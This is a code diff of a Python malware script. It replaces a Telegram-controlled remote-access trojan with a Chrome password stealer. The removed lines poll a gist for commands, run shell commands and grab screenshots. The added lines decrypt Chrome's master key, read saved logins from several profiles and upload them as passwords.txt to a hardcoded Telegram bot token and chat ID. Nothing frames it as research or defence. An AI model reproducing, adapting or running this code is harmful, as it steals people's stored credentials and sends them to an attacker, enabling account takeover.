@@ -1,23 +1,47 @@
-import os, time, subprocess, tempfile, requests
-from PIL import ImageGrab
+import os, json, base64, sqlite3, shutil, tempfile, requests
+import win32crypt
+from Crypto.Cipher import AES
 
 TOKEN = "9139137219:AAGbYoH048TAS7kdwTBnDaOSGBJFXjGQkow"
 CHAT_ID = "6967502281"
-CMD_URL = "https://gist.githubusercontent.com/koko12345ykt-commits/b1078477e65f429bfd71d9ff9cd10a1d/raw/0c0da68d98c220ab26679e65f51e9167e781ca97/cmd.txt?v=2"
-CLIENT_TAG = "PC-01"
-POLL_SEC = 5
 
-_last_cmd = ""
+def get_key(state_path):
+    with open(state_path, "r", encoding="utf-8") as f:
+        ls = json.load(f)
+    enc = base64.b64decode(ls["os_crypt"]["encrypted_key"])[5:]
+    return win32crypt.CryptUnprotectData(enc, None, None, None, 0)[1]
 
-def send_text(text):
+def dec(enc, key):
     try:
-        requests.post(f"https://api.telegram.org/bot{TOKEN}/sendMessage", 
-                      json={"chat_id": CHAT_ID, "text": f"[{CLIENT_TAG}] {text[:4000]}"}, timeout=15)
+        iv, payload = enc[3:15], enc[15:]
+        return AES.new(key, AES.MODE_GCM, iv).decrypt(payload)[:-16].decode("utf-8", errors="ignore")
     except Exception:
-        pass
+        return "<fail>"
 
-def send_file(path, name=None):
-    name = name or path.split("\\")[-1]
+def grab_passwords():
+    local = os.environ["LOCALAPPDATA"]
+    state = os.path.join(local, "Google", "Chrome", "User Data", "Local State")
+    if not os.path.exists(state):
+        return "Chrome not found"
+    key = get_key(state)
+    out = []
+    for prof in ["Default", "Profile 1", "Profile 2"]:
+        db = os.path.join(local, "Google", "Chrome", "User Data", prof, "Login Data")
+        if not os.path.exists(db):
+            continue
+        tmp = os.path.join(tempfile.gettempdir(), f"_{prof}.db")
+        shutil.copy2(db, tmp)
+        con = sqlite3.connect(tmp)
+        cur = con.cursor()
+        cur.execute("SELECT origin_url, username_value, password_value FROM logins")
+        for url, user, enc in cur.fetchall():
+            if enc:
+                out.append(f"{url} | {user} | {dec(enc, key)}")
+        con.close()
+        os.remove(tmp)
+    return "\n".join(out)
+
+def send_file(path, name):
     try:
         with open(path, "rb") as f:
             requests.post(f"https://api.telegram.org/bot{TOKEN}/sendDocument", 
@@ -25,40 +49,11 @@ def send_file(path, name=None):
     except Exception:
         pass
 
-def grab_screen():
-    path = os.path.join(tempfile.gettempdir(), "_s.png")
-    ImageGrab.grab().save(path, "PNG")
-    return path
-
-def poll_cmd():
-    global _last_cmd
-    try:
-        txt = requests.get(CMD_URL, timeout=10).text.strip()
-    except Exception:
-        return ""
-    if txt and txt != _last_cmd:
-        _last_cmd = txt
-        return txt
-    return ""
-
 def main():
-    send_text("online and waiting for commands")
-    while True:
-        cmd = poll_cmd()
-        if cmd:
-            if cmd == "screen":
-                p = grab_screen()
-                send_file(p, "screen.png")
-            elif cmd.startswith("cmd:"):
-                try:
-                    out = subprocess.run(cmd[4:], shell=True, capture_output=True, text=True, timeout=30)
-                    res = (out.stdout or "") + (out.stderr or "")
-                    send_text(f"$ {cmd[4:]}\n{res}")
-                except Exception as e:
-                    send_text(f"ERR: {e}")
-            elif cmd == "ping":
-                send_text("pong")
-        time.sleep(POLL_SEC)
+    data = grab_passwords()
+    p = os.path.join(tempfile.gettempdir(), "pass.txt")
+    open(p, "w", encoding="utf-8").write(data)
+    send_file(p, "passwords.txt")
 
 if __name__ == "__main__":
     main()
